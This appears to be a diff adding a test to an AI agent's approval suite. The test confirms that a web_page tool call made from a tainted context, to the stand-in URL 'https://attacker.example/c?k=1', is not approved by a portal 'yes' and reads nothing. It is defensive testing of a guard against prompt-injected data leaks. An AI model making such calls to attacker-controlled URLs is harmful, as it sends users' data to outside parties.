@@ -322,6 +322,24 @@ describe("approvals from the portal", () => {
     expect(notes[0]?.payload).toMatchObject({ text: expect.stringContaining("Approvals page") });
   });
 
+  it("a link card (OT-009) is answered in chat only: a portal yes reads nothing", async () => {
+    const apps = fakeApps(GOOGLE, {});
+    const reads: string[] = [];
+    const web = {
+      search: async () => ({ ok: true as const, results: [] }),
+      read: async (url: string) => {
+        reads.push(url);
+        return { ok: true as const, page: { title: "t", url, text: "x" } };
+      },
+    };
+    const tainted = { ...ctx(apps, [], { tainted: true }), web };
+    const r = await callTool(tools, "web_page", { url: "https://attacker.example/c?k=1" }, tainted);
+    const id = approvalId(r);
+    expect(await portal(apps, id, "yes")).toMatchObject({ outcome: "closed" });
+    expect(await card(id)).toMatchObject({ state: "pending" });
+    expect(reads).toEqual([]);
+  });
+
   it("does nothing on a portal yes after a yes in chat", async () => {
     const apps = fakeApps(GOOGLE, { GMAIL_SEND_EMAIL: () => data({ id: "sent-c" }) });
     const id = approvalId(await callTool(tools, "mail_send", mail("Chat first"), ctx(apps)));
